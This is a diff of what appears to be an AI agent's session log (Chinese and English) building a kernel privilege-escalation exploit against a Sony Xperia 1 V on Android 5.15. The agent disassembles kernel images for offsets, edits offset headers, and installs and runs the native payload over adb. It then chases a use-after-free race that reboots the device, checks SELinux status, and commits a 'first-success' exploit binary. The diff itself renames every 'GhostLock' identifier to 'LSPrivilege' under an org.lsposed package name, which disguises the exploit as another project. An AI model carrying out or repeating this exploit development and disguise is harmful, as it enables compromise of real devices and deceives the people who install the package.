 > for g in r: print(f'{g[0]:#x}-{g[-1]+4:#x}',len(g))
 > PY
-> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0x1777904 --stop-address=0x1778dc4 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image > /tmp/sony-full.txt
-> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0xffffffc009770fa4 --stop-address=0xffffffc009772464 /private/tmp/ghostlock-research/adapt/Target/kernel_5-15-180-vmlinux.elf > /tmp/poco-full.txt
+> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0x1777904 --stop-address=0x1778dc4 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image > /tmp/sony-full.txt
+> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0xffffffc009770fa4 --stop-address=0xffffffc009772464 /private/tmp/lsprivilege-research/adapt/Target/kernel_5-15-180-vmlinux.elf > /tmp/poco-full.txt
 > rg -n '\bstr\s+x2[0-9]|\bstr\s+x1[0-9]|rb_erase' /tmp/poco-full.txt | head -100`
 > - Ran `rg -n '\bbl\b' /tmp/sony-full.txt | head -35
 > rg -n '\bbl\b' /tmp/poco-full.txt | head -35
-> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0xa57920 --stop-address=0xa57b80 /private/tmp/ghostlock-research/adapt/Target/kernel_5-15-180-vmlinux.elf > /tmp/poco-rb.txt
+> /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0xa57920 --stop-address=0xa57b80 /private/tmp/lsprivilege-research/adapt/Target/kernel_5-15-180-vmlinux.elf > /tmp/poco-rb.txt
 > sed -n '345,425p' /tmp/sony-full.txt
 > sed -n '345,425p' /tmp/poco-full.txt`
-> - Ran `nm -n /private/tmp/ghostlock-research/adapt/Target/kernel_5-15-180-vmlinux.elf 2>/dev/null | rg ' (rb_erase|rb_insert_color|rb_next)$'
+> - Ran `nm -n /private/tmp/lsprivilege-research/adapt/Target/kernel_5-15-180-vmlinux.elf 2>/dev/null | rg ' (rb_erase|rb_insert_color|rb_next)$'
 > python3 - <<'PY'
 > from pathlib import Path
-> s=Path('/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
-> p=Path('/private/tmp/ghostlock-research/adapt/Target/kernel_5-15-180').read_bytes()
+> s=Path('/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
+> p=Path('/private/tmp/lsprivilege-research/adapt/Target/kernel_5-15-180').read_bytes()
 > A=s[0xa5ac70:0xa5ac70+0x300];B=p[0xa57920:0xa57920+0x300]
 > print('rb bytes different',sum(a!=b for a,b in zip(A,B)))
 > for i in range(0,len(A),4):
@@ -2889,17 +2889,17 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Explored 3 searches, 2 lists</summary>
 >
-> - Listed files in `A301SO_GhostLock_Analysis`
+> - Listed files in `A301SO_LSPrivilege_Analysis`
 > - Searched for `kall|symbol|system\.map|vmlinux|report|json`
 > - Listed files in `adapt`
 > - Searched for `Sony|xperia|symbols|kallsyms`
-> - Searched for `sock_common_setsockopt|udp_setsockopt|__sys_setsockopt|__arm64_sys_setsockopt|ip_setsockopt` in `A301SO_GhostLock_Analysis`
+> - Searched for `sock_common_setsockopt|udp_setsockopt|__sys_setsockopt|__arm64_sys_setsockopt|ip_setsockopt` in `A301SO_LSPrivilege_Analysis`
 >
 > </details>
 >
-> - Ran `tools/extract_rs/target/release/ghostlock-extract --help 2>&1 | head -120
-> cat /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/profile-summary.json
-> cat /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/offsets-unverified.json | head -100`
+> - Ran `tools/extract_rs/target/release/lsprivilege-extract --help 2>&1 | head -120
+> cat /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/profile-summary.json
+> cat /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/offsets-unverified.json | head -100`
 >
 > <details><summary>Explored a file, a search</summary>
 >
@@ -2908,11 +2908,11 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > </details>
 >
-> - Ran `for s in __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/boot.img "$s"; done`
+> - Ran `for s in __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/boot.img "$s"; done`
 >
-> - Ran `for spec in '124c504 124c584 arm' '124c544 124c6c4 sys' '125d524 125d624 sock' '145f660 145f700 udp' '140dce4 140de00 ip'; do set -- $spec; /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0x$1 --stop-address=0x$2 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image | head -35; done`
+> - Ran `for spec in '124c504 124c584 arm' '124c544 124c6c4 sys' '125d524 125d624 sock' '145f660 145f700 udp' '140dce4 140de00 ip'; do set -- $spec; /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=0x$1 --stop-address=0x$2 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image | head -35; done`
 >
-> - Ran `while read start stop name; do echo "### $name"; /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=$start --stop-address=$stop /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image | head -35; done <<'EOF'
+> - Ran `while read start stop name; do echo "### $name"; /opt/homebrew/opt/llvm/bin/llvm-objdump -d --start-address=$start --stop-address=$stop /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image | head -35; done <<'EOF'
 > 0x124c504 0x124c584 arm
 > 0x124c544 0x124c6c4 sys
 > 0x125d524 0x125d624 sock
@@ -2934,11 +2934,11 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > - Wrote `./src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h` (+3 -1)
 >
-> - Ran `./gradlew --no-configuration-cache --no-daemon buildGhostlockNative --rerun-tasks`
+> - Ran `./gradlew --no-configuration-cache --no-daemon buildLSPrivilegeNative --rerun-tasks`
 >
-> - Ran `python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_515_PHASE1_PROBE=1 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_off40_phase1.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_515_PHASE1_PROBE=1 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_off40_phase1.log`
 >
 > </details>
 >
@@ -2946,7 +2946,7 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_off40_w1_stream.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_off40_w1_stream.log`
 >
 > </details>
 >
@@ -2958,18 +2958,18 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > <details><summary>Explored 5 files, 2 searches</summary>
 >
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 > - Read `./src/core/fops.c`
 > - Searched for `static long futex_raw|futex_raw\(` in `poc_mcastv2.c`
 > - Searched for `long futex_op|futex_op\(` in `common.h`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 > - Read `./src/core/util.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 >
 > </details>
 >
-> - Ran `rg -n 'SIGUSR1|sigusr1' /private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c | head -40
-> sed -n '180,220p' /private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c
+> - Ran `rg -n 'SIGUSR1|sigusr1' /private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c | head -40
+> sed -n '180,220p' /private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c
 > rg -n 'sigaction\(SIGUSR1|SIGUSR1' src/core/*.c`
 >
 > </details>
@@ -2980,14 +2980,14 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > - Wrote `./src/core/main.c` (+11 -3)
 >
-> - Ran `./gradlew --no-configuration-cache --no-daemon buildGhostlockNative --rerun-tasks >/tmp/ghostlock-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-apk-build.log && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `./gradlew --no-configuration-cache --no-daemon buildLSPrivilegeNative --rerun-tasks >/tmp/lsprivilege-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-apk-build.log && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_W1_ONLY=1 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_legacy_w1_stream.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_W1_ONLY=1 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_legacy_w1_stream.log`
 >
 > <details><summary>Explored 2 files, a search</summary>
 >
 > - Read `./src/core/main.c`
-> - Searched for `GHOSTLOCK_515_RESIDENT` in `main.c`
+> - Searched for `LSPRIVILEGE_515_RESIDENT` in `main.c`
 > - Read `./src/core/main.c`
 >
 > </details>
@@ -3004,13 +3004,13 @@ SHA-256：`b894f54cf54b29bad999a04bd2826b5e8191a196a5bf832e5251083a58ea1f4f`
 >
 > - Read `./src/core/main.c`
 > - Read `./src/core/main.c`
-> - Searched for `GHOSTLOCK_515_RESIDENT` in `main.c`
+> - Searched for `LSPRIVILEGE_515_RESIDENT` in `main.c`
 >
 > </details>
 >
-> - Ran `./gradlew --no-configuration-cache --no-daemon buildGhostlockNative --rerun-tasks >/tmp/ghostlock-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-apk-build.log && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `./gradlew --no-configuration-cache --no-daemon buildLSPrivilegeNative --rerun-tasks >/tmp/lsprivilege-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-apk-build.log && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' && shasum -a 256 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_W1_ONLY=1 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_legacy_w1_stream2.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_W1_ONLY=1 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_legacy_w1_stream2.log`
 >
 > - Ran `adb get-state 2>&1 || true; tail -80 runlogs/xperia_legacy_w1_stream2.log`
 >
@@ -3030,7 +3030,7 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 设备已恢复。请解锁手机，我再部署带分阶段标记的版本。
 
 > 已解锁，下次失败先提交目前的进展，然后新分支回滚到第一次成功时之前的状态并尝试复现
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
+> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/build.gradle.kts)
 
 <details><summary>14 previous messages</summary>
 
@@ -3042,8 +3042,8 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > git log --oneline --decorate -20
 > git reflog --date=iso -25`
 > - Wrote `./src/core/main.c` (+10 -1)
-> - Ran `./gradlew --no-configuration-cache --no-daemon buildGhostlockNative --rerun-tasks >/tmp/ghostlock-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-apk-build.log && adb install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_W1_ONLY=1 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_legacy_marked_w1.log`
+> - Ran `./gradlew --no-configuration-cache --no-daemon buildLSPrivilegeNative --rerun-tasks >/tmp/lsprivilege-native-build.log && python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)' && ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-apk-build.log && adb install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_W1_ONLY=1 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_legacy_marked_w1.log`
 >
 > </details>
 >
@@ -3052,39 +3052,39 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > <details><summary>Ran 2 commands</summary>
 >
 > - Ran `git status --short
-> file 'ghostlock 2' 'ghostlock 3' 'ghostlock 4' 'ghostlock 5' 2>/dev/null
-> ls -lh 'ghostlock 2' 'ghostlock 3' 'ghostlock 4' 'ghostlock 5' 2>/dev/null
+> file 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4' 'lsprivilege 5' 2>/dev/null
+> ls -lh 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4' 'lsprivilege 5' 2>/dev/null
 > cat .gitignore`
-> - Ran `git add Makefile README.md README_ZH.md ARCHITECTURE.md build.gradle.kts app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt app/src/main/kotlin/com/ghostlock/app/domain/usecase/OffsetMatching.kt app/src/main/res/values-zh/strings.xml app/src/main/res/values/strings.xml src/core/common.h src/core/fops.c src/core/main.c src/core/offsets_json.c src/core/runtime_struct_offsets.h src/core/util.c src/kernels/offsets.h src/kernels/5.15.149-android13-8-00014-gc9d85e7bb1b8-ab12401371 src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557 src/kernels/5.15.74-android13-8-04992-g623fe372881f-ab10534577 tools/extract_rs/src/boot.rs tools/extract_rs/src/derive.rs tools/extract_rs/src/main.rs tools/extract_rs/src/report.rs tools/extract_rs/src/symbols.rs tools/extract_rs/examples/lookup_offset.rs && git diff --cached --stat && git commit -m 'Add Xperia 1 V Android 5.15 research support'`
+> - Ran `git add Makefile README.md README_ZH.md ARCHITECTURE.md build.gradle.kts app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/OffsetMatching.kt app/src/main/res/values-zh/strings.xml app/src/main/res/values/strings.xml src/core/common.h src/core/fops.c src/core/main.c src/core/offsets_json.c src/core/runtime_struct_offsets.h src/core/util.c src/kernels/offsets.h src/kernels/5.15.149-android13-8-00014-gc9d85e7bb1b8-ab12401371 src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557 src/kernels/5.15.74-android13-8-04992-g623fe372881f-ab10534577 tools/extract_rs/src/boot.rs tools/extract_rs/src/derive.rs tools/extract_rs/src/main.rs tools/extract_rs/src/report.rs tools/extract_rs/src/symbols.rs tools/extract_rs/examples/lookup_offset.rs && git diff --cached --stat && git commit -m 'Add Xperia 1 V Android 5.15 research support'`
 >
 > </details>
 >
-> 当前进展已提交为 `13f425f`。工作区里保留的 `ghostlock 2` 到 `ghostlock 6` 是每次构建产生的历史 native 二进制快照，其中最早的 `ghostlock 2` 时间为昨晚 20:56，可作为第一次成功附近的精确可执行证据。我现在创建回滚复现分支，并从这些快照判断成功前使用的路径。
+> 当前进展已提交为 `13f425f`。工作区里保留的 `lsprivilege 2` 到 `lsprivilege 6` 是每次构建产生的历史 native 二进制快照，其中最早的 `lsprivilege 2` 时间为昨晚 20:56，可作为第一次成功附近的精确可执行证据。我现在创建回滚复现分支，并从这些快照判断成功前使用的路径。
 >
 > <details><summary>Ran a command</summary>
 >
 > - Ran `git switch -c xperia-first-success-repro 7c63bb9
-> for f in 'ghostlock 2' 'ghostlock 3' 'ghostlock 4' 'ghostlock 5' 'ghostlock 6'; do echo "### $f $(shasum -a 256 "$f" | cut -c1-16)"; strings "$f" | rg 'resident writer|mcast ghost disarm|W1-only|5\.15 profile|mcast route|offsets matched|policycap repair' | head -20; done
+> for f in 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4' 'lsprivilege 5' 'lsprivilege 6'; do echo "### $f $(shasum -a 256 "$f" | cut -c1-16)"; strings "$f" | rg 'resident writer|mcast ghost disarm|W1-only|5\.15 profile|mcast route|offsets matched|policycap repair' | head -20; done
 > git status --short`
 >
 > </details>
 >
 > 快照特征确认：
 >
-> - `ghostlock 2`：one-shot MCAST + disarm，没有 resident，也没有后来加入的 policycap repair，最接近第一次成功前状态。
-> - `ghostlock 3/4`：后续 one-shot 变体。
-> - `ghostlock 5/6`：resident 版本。
+> - `lsprivilege 2`：one-shot MCAST + disarm，没有 resident，也没有后来加入的 policycap repair，最接近第一次成功前状态。
+> - `lsprivilege 3/4`：后续 one-shot 变体。
+> - `lsprivilege 5/6`：resident 版本。
 >
-> 我会在新分支上用 `ghostlock 2` 原始二进制重新打包，校验 APK 内 native 哈希一致后自动安装并执行，以避免靠手工反向重建当时代码。
+> 我会在新分支上用 `lsprivilege 2` 原始二进制重新打包，校验 APK 内 native 哈希一致后自动安装并执行，以避免靠手工反向重建当时代码。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `cp 'ghostlock 2' ghostlock
+> - Ran `cp 'lsprivilege 2' lsprivilege
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-build.log
+> ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-build.log
 > APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1)
-> unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-libghostlock.so
-> shasum -a 256 'ghostlock 2' /tmp/repro-libghostlock.so "$APK"
+> unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-liblsprivilege.so
+> shasum -a 256 'lsprivilege 2' /tmp/repro-liblsprivilege.so "$APK"
 > adb install -r "$APK"`
 >
 > </details>
@@ -3097,25 +3097,25 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > which cargo rustc rustup
 > cargo --version; rustc --version; rustup show active-toolchain; rustup target list --installed | rg android`
 > - Ran `ps -axo pid,etime,state,%cpu,command | rg 'cargo|rustc|GradleDaemon|gradle-wrapper' | head -30
-> tail -30 /tmp/ghostlock-repro-build.log`
+> tail -30 /tmp/lsprivilege-repro-build.log`
 > - Ran `git checkout 13f425f -- build.gradle.kts
 > python3 -c 'import shutil; shutil.rmtree("app/build", ignore_errors=True)'
-> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/ghostlock-repro-build.log`
+> RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug >/tmp/lsprivilege-repro-build.log`
 > - Ran `python3 - <<'PY'
 > import shutil
 > for p in ('app/build','buildSrc/build','build'):
 >  shutil.rmtree(p,ignore_errors=True)
 > PY
 > RUSTC="$(rustup which rustc)" RUSTDOC="$(rustup which rustdoc)" ./gradlew --no-configuration-cache --no-daemon :app:assembleDebug`
-> - Ran `APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); unzip -p "$APK" lib/arm64-v8a/libghostlock.so > /tmp/repro-libghostlock.so; shasum -a 256 'ghostlock 2' /tmp/repro-libghostlock.so "$APK"; adb install -r "$APK"`
+> - Ran `APK=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' | head -1); unzip -p "$APK" lib/arm64-v8a/liblsprivilege.so > /tmp/repro-liblsprivilege.so; shasum -a 256 'lsprivilege 2' /tmp/repro-liblsprivilege.so "$APK"; adb install -r "$APK"`
 >
 > </details>
 >
-> 历史 APK 已验证：包内 `libghostlock.so` 与 `ghostlock 2` 快照 SHA-256 完全一致（`0d567bc6…9066b`）。现在按第一次成功时使用的 3/4 CPU 组合自动执行完整历史流程，并实时保存日志。
+> 历史 APK 已验证：包内 `liblsprivilege.so` 与 `lsprivilege 2` 快照 SHA-256 完全一致（`0d567bc6…9066b`）。现在按第一次成功时使用的 3/4 CPU 组合自动执行完整历史流程，并实时保存日志。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `LIBDIR=$(adb shell dumpsys package com.ghostlock.app | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 \"$LIBDIR/arm64/libghostlock.so\" 2>&1'" | tee runlogs/xperia_first_success_snapshot_repro.log`
+> - Ran `LIBDIR=$(adb shell dumpsys package org.lsposed.lsprivilege | sed -n 's/^[[:space:]]*legacyNativeLibraryDir=//p' | head -1 | tr -d '\r'); adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 \"$LIBDIR/arm64/liblsprivilege.so\" 2>&1'" | tee runlogs/xperia_first_success_snapshot_repro.log`
 >
 > </details>
 >
@@ -3125,12 +3125,12 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 >
 > - Ran `adb wait-for-device; adb shell 'while [ "$(getprop sys.boot_completed)" != 1 ]; do sleep 1; done; echo boot=1; uptime; cat /sys/fs/selinux/enforce 2>/dev/null'`
 > - Ran ``mkdir -p repro/xperia-first-success
-    > cp 'ghostlock 2' repro/xperia-first-success/libghostlock.so
+    > cp 'lsprivilege 2' repro/xperia-first-success/liblsprivilege.so
     > cp runlogs/xperia_first_success_snapshot_repro.log repro/xperia-first-success/reproduction.log
     > cat > repro/xperia-first-success/README.md <<'EOF'
 > # Xperia 1 V first-success snapshot
 >
-> This directory preserves the earliest native GhostLock binary left by the
+> This directory preserves the earliest native LSPrivilege binary left by the
 > original Xperia A301SO test series, before the resident 5.15 writer and
 > policycap-repair experiments.
 >
@@ -3148,9 +3148,9 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 > git commit -m 'Preserve pre-resident Xperia reproduction baseline'
 > git status --short
 > git log --oneline --decorate -3``
-> - Ran `git add -f repro/xperia-first-success/libghostlock.so && git commit --amend --no-edit
+> - Ran `git add -f repro/xperia-first-success/liblsprivilege.so && git commit --amend --no-edit
 > git show --stat --oneline HEAD
-> shasum -a 256 repro/xperia-first-success/libghostlock.so`
+> shasum -a 256 repro/xperia-first-success/liblsprivilege.so`
 >
 > </details>
 </details>
@@ -3167,10 +3167,10 @@ one-shot 测试在 `consumer thread running` 后进入 UAF 竞争窗口并重启
 这表明首次成功主要依赖当时的竞争时序或内核堆状态。
 
 > 没有按章
-> [@build.gradle.kts](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/build.gradle.kts)
